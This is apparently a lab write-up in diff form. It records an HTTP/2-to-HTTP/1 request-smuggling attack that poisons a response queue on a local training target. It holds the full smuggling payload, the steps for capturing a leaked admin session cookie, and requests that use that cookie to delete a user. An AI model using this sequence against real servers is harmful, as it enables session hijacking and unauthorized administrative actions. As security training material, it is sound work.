@@ -1,0 +1,22 @@
+﻿Response queue poisoning via H2.TE request smuggling — raw transcript (local lab, verified)
+
+  frontend :3800  (H2 → H1 downgrade, Transfer-Encoding copied verbatim) → backend :3001
+  admin ghost login: every 10s a 302 Set-Cookie lands on the shared upstream queue
+
+--- STEP 1: desync + poison ---
+POST /x HTTP/2
+Transfer-Encoding: chunked
+DATA: "0\r\n\r\nGET /x HTTP/1.1\r\nHost: academy.lvh.me:3800\r\n\r\n"
+-> HTTP 404 (own request; the smuggled GET /x is queued as the next request)
+
+--- STEP 2: fetch until the admin 302 leaks ---
+fetch #1..6: 404
+fetch #7   : 302        <- QUEUED admin response leaked!
+   Set-Cookie: session=admin-26761201b23e8a9b; HttpOnly
+
+--- STEP 3: use the stolen cookie ---
+GET /admin HTTP/2  Cookie: session=admin-26761201b23e8a9b
+-> 200 (admin panel)
+GET /admin/delete?username=carlos HTTP/2  Cookie: session=admin-26761201b23e8a9b
+-> 200 "carlos deleted!"
+GET /  -> solved banner
